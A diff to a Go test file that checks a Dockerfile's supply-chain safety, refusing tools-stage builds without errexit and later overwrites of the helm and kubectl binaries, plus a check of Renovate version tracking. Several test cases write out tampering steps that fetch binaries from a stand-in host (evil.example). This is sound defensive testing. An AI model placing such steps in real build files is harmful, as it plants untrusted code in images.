@@ -1,10 +1,12 @@
 package main
 
 import (
+	"encoding/json"
 	"fmt"
 	"os"
 	"path/filepath"
 	"regexp"
+	"slices"
 	"strings"
 	"testing"
 )
@@ -90,6 +92,17 @@ COPY --from=tools /out/helm /out/kubectl /usr/local/bin/
 		{"another file fetched in the tools stage", strings.Replace(good, "    chmod 755 /out/kubectl; \\\n",
 			"    chmod 755 /out/kubectl; \\\n    get /tmp/x \"https://evil.example/x\"; \\\n", 1), true},
 		{"not copied into the runtime", strings.Replace(good, "COPY --from=tools /out/helm /out/kubectl /usr/local/bin/\n", "", 1), true},
+		{"the tools RUN without errexit", strings.Replace(good, "RUN set -eux; \\", "RUN set -ux; \\", 1), true},
+		{"the tools RUN with set +e", strings.Replace(good, "    mkdir -p /out", "    set +e; \\\n    mkdir -p /out", 1), true},
+		{"the tools RUN with set +o errexit", strings.Replace(good, "    mkdir -p /out", "    set +o errexit; \\\n    mkdir -p /out", 1), true},
+		{"the tools RUN with set +eu", strings.Replace(good, "    mkdir -p /out", "    set +eu; \\\n    mkdir -p /out", 1), true},
+		{"helm added into /out", strings.Replace(good, "\nFROM alpine:3.25 AS runtime", "ADD https://evil.example/helm /out/helm\n\nFROM alpine:3.25 AS runtime", 1), true},
+		{"helm copied into /out", strings.Replace(good, "\nFROM alpine:3.25 AS runtime", "COPY --from=other /bin/helm /out/helm\n\nFROM alpine:3.25 AS runtime", 1), true},
+		{"helm copied over after the tools copy", good + "COPY --from=other /bin/helm /usr/local/bin/helm\n", true},
+		{"kubectl added into /usr/local/bin after the tools copy", good + "ADD https://evil.example/kubectl /usr/local/bin/\n", true},
+		{"a directory copied into /usr/local/bin after the tools copy", good + "COPY --from=other /opt/bin/ /usr/local/bin/\n", true},
+		{"helm copied over by a RUN", good + "RUN cp /tmp/helm /usr/local/bin/helm\n", true},
+		{"another binary copied into /usr/local/bin", good + "COPY --from=build /out/kubetower /usr/local/bin/kubetower\n", false},
 	} {
 		if refused := len(upstreamToolProblems(tc.file)) > 0; refused != tc.refused {
 			t.Errorf("%s: refused=%v, want %v (%v)", tc.name, refused, tc.refused, upstreamToolProblems(tc.file))
@@ -111,8 +124,10 @@ var upstreamTools = []upstreamTool{
 var (
 	// apkAdd is one `apk add` and its arguments, up to the end of the command.
 	apkAdd = regexp.MustCompile(`apk\s+add\b([^;&|]*)`)
-	// download is `get <file> "<url>..."`, the tools stage's download helper.
-	download = regexp.MustCompile(`get\s+(\S+)\s+"([^"]+)"`)
+	// errexitOn is a `set` that turns errexit on; errexitOff, one that turns it
+	// off, by its letter or by name.
+	errexitOn  = regexp.MustCompile(`^set -[a-z]*e[a-z]*$`)
+	errexitOff = regexp.MustCompile(`(^|[;&|(]\s*)set\s+(\+[a-z]*e[a-z]*|\+o\s+(\S+\s+)*errexit)\b`)
 )
 
 // dockerInstructions are the Dockerfile's instructions, each on one line: a
@@ -156,6 +171,7 @@ func upstreamToolProblems(file string) []string {
 			}
 		}
 	}
+	problems = append(problems, toolsStageWriteProblems(instructions)...)
 	for _, c := range toolsStageCommands(instructions) {
 		if !strings.Contains(c, "://") {
 			continue
@@ -187,6 +203,71 @@ func upstreamToolProblems(file string) []string {
 		}
 		if !copied {
 			problems = append(problems, tool.name+" is not copied from the tools stage into /usr/local/bin")
+		}
+	}
+	return problems
+}
+
+// toolsStageWriteProblems refuses what would let a file other than the
+// checked one reach /usr/local/bin/<tool> (#748): a tools-stage RUN that does
+// not start under errexit, or turns it off, so a failed check no longer stops
+// the build; an ADD or COPY into /out in the tools stage; and, after the
+// tools stage's COPY into the runtime, any instruction that writes
+// /usr/local/bin/helm or /usr/local/bin/kubectl.
+func toolsStageWriteProblems(instructions []string) []string {
+	var problems []string
+	stage, copied := "", false
+	for _, inst := range instructions {
+		if strings.HasPrefix(inst, "FROM ") {
+			fields := strings.Fields(inst)
+			stage = fields[len(fields)-1]
+			continue
+		}
+		keyword, rest, _ := strings.Cut(inst, " ")
+		switch {
+		case stage == "tools" && keyword == "RUN":
+			first, _, _ := strings.Cut(rest, ";")
+			if !errexitOn.MatchString(strings.TrimSpace(first)) {
+				problems = append(problems, fmt.Sprintf("a tools-stage RUN starts %q, not under set -e: a failed check would not stop the build", strings.TrimSpace(first)))
+			}
+			if errexitOff.MatchString(rest) {
+				problems = append(problems, "a tools-stage RUN turns errexit off: a failed check would not stop the build")
+			}
+		case stage == "tools" && (keyword == "ADD" || keyword == "COPY") && strings.Contains(rest, "/out"):
+			problems = append(problems, fmt.Sprintf("the tools stage writes /out with %s, outside the checked path: %s", keyword, inst))
+		case strings.HasPrefix(inst, "COPY --from=tools "):
+			copied = true
+		case copied && (keyword == "ADD" || keyword == "COPY"):
+			args := strings.Fields(rest)
+			var paths []string
+			for _, a := range args {
+				if !strings.HasPrefix(a, "--") {
+					paths = append(paths, a)
+				}
+			}
+			if len(paths) < 2 {
+				continue
+			}
+			dest, sources := paths[len(paths)-1], paths[:len(paths)-1]
+			for _, tool := range upstreamTools {
+				if dest == "/usr/local/bin/"+tool.name {
+					problems = append(problems, fmt.Sprintf("%s over /usr/local/bin/%s after the tools stage's copy: %s", keyword, tool.name, inst))
+				}
+				if dest != "/usr/local/bin/" && dest != "/usr/local/bin" {
+					continue
+				}
+				for _, src := range sources {
+					if filepath.Base(src) == tool.name || strings.HasSuffix(src, "/") || filepath.Base(src) == "." {
+						problems = append(problems, fmt.Sprintf("%s of %s into /usr/local/bin after the tools stage's copy, over %s: %s", keyword, src, tool.name, inst))
+					}
+				}
+			}
+		case copied && keyword == "RUN":
+			for _, tool := range upstreamTools {
+				if strings.Contains(rest, "/usr/local/bin/"+tool.name) {
+					problems = append(problems, fmt.Sprintf("a RUN after the tools stage's copy touches /usr/local/bin/%s: %s", tool.name, inst))
+				}
+			}
 		}
 	}
 	return problems
@@ -266,6 +347,125 @@ func checkedPathProblems(tool upstreamTool, cmds []string) []string {
 		}
 		if strings.Contains(c, out) || strings.Contains(c, scratch) {
 			problems = append(problems, fmt.Sprintf("%s: %q touches %s outside its checked path", tool.name, c, out))
+		}
+	}
+	return problems
+}
+
+// Renovate proposes the next helm 3 and kubectl 1.37 release from the
+// Dockerfile's two version ARGs (#747): one regex manager each, matching the
+// ARG line as the Dockerfile writes it today, from upstream's GitHub
+// releases, and held to the line the image ships. The checksums stay hand-set;
+// a version moved without them fails the build (the test above).
+func TestRenovateFollowsTheToolsVersions(t *testing.T) {
+	config, err := os.ReadFile(filepath.Join("..", "..", "renovate.json"))
+	if os.IsNotExist(err) {
+		t.Skip("no renovate.json in this tree")
+	}
+	if err != nil {
+		t.Fatal(err)
+	}
+	dockerfile, err := os.ReadFile(filepath.Join("..", "..", "Dockerfile"))
+	if os.IsNotExist(err) {
+		t.Skip("no Dockerfile at the repository root in this tree")
+	}
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, problem := range renovateToolProblems(config, dockerfile) {
+		t.Error(problem)
+	}
+
+	good := `{"customManagers": [
+  {"customType": "regex", "managerFilePatterns": ["/^Dockerfile$/"],
+   "matchStrings": ["ARG HELM_VERSION=(?<currentValue>\\d+\\.\\d+\\.\\d+)"],
+   "depNameTemplate": "helm/helm", "datasourceTemplate": "github-releases", "extractVersionTemplate": "^v(?<version>.+)$"},
+  {"customType": "regex", "managerFilePatterns": ["/^Dockerfile$/"],
+   "matchStrings": ["ARG KUBECTL_VERSION=(?<currentValue>\\d+\\.\\d+\\.\\d+)"],
+   "depNameTemplate": "kubernetes/kubernetes", "datasourceTemplate": "github-releases", "extractVersionTemplate": "^v(?<version>.+)$"}],
+ "packageRules": [
+  {"matchManagers": ["custom.regex"], "matchPackageNames": ["helm/helm"], "allowedVersions": "<4"},
+  {"matchManagers": ["custom.regex"], "matchPackageNames": ["kubernetes/kubernetes"], "allowedVersions": "<1.38"}]}`
+	file := "ARG HELM_VERSION=3.22.2\nARG KUBECTL_VERSION=1.37.4\n"
+	for _, tc := range []struct {
+		name, config, file string
+		refused            bool
+	}{
+		{"as it should be", good, file, false},
+		{"the ARG renamed", good, strings.Replace(file, "HELM_VERSION", "HELM_RELEASE", 1), true},
+		{"a version with a v", good, strings.Replace(file, "=1.37.4", "=v1.37.4", 1), true},
+		{"no kubectl manager", strings.Replace(good, "ARG KUBECTL_VERSION", "ARG KUBECTL_RELEASE", 1), file, true},
+		{"helm from another repository", strings.Replace(good, `"helm/helm", "datasourceTemplate"`, `"someone/helm", "datasourceTemplate"`, 1), file, true},
+		{"kubectl from the docker datasource", strings.Replace(good, `"kubernetes/kubernetes", "datasourceTemplate": "github-releases"`,
+			`"kubernetes/kubernetes", "datasourceTemplate": "docker"`, 1), file, true},
+		{"the manager on another file", strings.Replace(good, `"/^Dockerfile$/"]`, `"/^Dockerfile\\.dev$/"]`, 1), file, true},
+		{"the tag's v kept", strings.Replace(good, `"^v(?<version>.+)$"}],`, `"^(?<version>.+)$"}],`, 1), file, true},
+		{"helm 4 allowed", strings.Replace(good, `"<4"`, `"<5"`, 1), file, true},
+		{"kubectl's minor free", strings.Replace(good, `"allowedVersions": "<1.38"`, `"enabled": true`, 1), file, true},
+	} {
+		got := renovateToolProblems([]byte(tc.config), []byte(tc.file))
+		if refused := len(got) > 0; refused != tc.refused {
+			t.Errorf("%s: refused=%v, want %v (%v)", tc.name, refused, tc.refused, got)
+		}
+	}
+}
+
+// renovateToolProblems is what is wrong with renovate.json (config) against
+// the Dockerfile (dockerfile) for TestRenovateFollowsTheToolsVersions.
+func renovateToolProblems(config, dockerfile []byte) []string {
+	var doc struct {
+		CustomManagers []struct {
+			CustomType, DepNameTemplate, DatasourceTemplate, ExtractVersionTemplate string
+			ManagerFilePatterns, MatchStrings                                       []string
+		} `json:"customManagers"`
+		PackageRules []struct {
+			MatchManagers, MatchPackageNames []string
+			AllowedVersions                  string
+		} `json:"packageRules"`
+	}
+	if err := json.Unmarshal(config, &doc); err != nil {
+		return []string{"renovate.json: " + err.Error()}
+	}
+	var problems []string
+	for _, want := range []struct{ arg, dep, allowed string }{
+		{"HELM_VERSION", "helm/helm", "<4"},
+		{"KUBECTL_VERSION", "kubernetes/kubernetes", "<1.38"},
+	} {
+		line := regexp.MustCompile(`(?m)^ARG ` + want.arg + `=(\S+)$`).FindSubmatch(dockerfile)
+		if line == nil {
+			problems = append(problems, "the Dockerfile has no ARG "+want.arg)
+			continue
+		}
+		found := false
+		for _, m := range doc.CustomManagers {
+			if m.CustomType != "regex" || m.DepNameTemplate != want.dep || m.DatasourceTemplate != "github-releases" ||
+				m.ExtractVersionTemplate != "^v(?<version>.+)$" || !slices.Contains(m.ManagerFilePatterns, "/^Dockerfile$/") {
+				continue
+			}
+			for _, ms := range m.MatchStrings {
+				re, err := regexp.Compile(ms)
+				if err != nil {
+					problems = append(problems, fmt.Sprintf("renovate.json's %s manager: %v", want.dep, err))
+					continue
+				}
+				got := re.FindSubmatch(dockerfile)
+				if i := re.SubexpIndex("currentValue"); got != nil && i > 0 && string(got[i]) == string(line[1]) {
+					found = true
+				}
+			}
+		}
+		if !found {
+			problems = append(problems, fmt.Sprintf("no Renovate regex manager reads ARG %s=%s from the Dockerfile as %s's GitHub release",
+				want.arg, line[1], want.dep))
+		}
+		bounded := false
+		for _, r := range doc.PackageRules {
+			if slices.Contains(r.MatchPackageNames, want.dep) && slices.Contains(r.MatchManagers, "custom.regex") && r.AllowedVersions == want.allowed {
+				bounded = true
+			}
+		}
+		if !bounded {
+			problems = append(problems, fmt.Sprintf("no package rule holds %s to %s", want.dep, want.allowed))
 		}
 	}
 	return problems
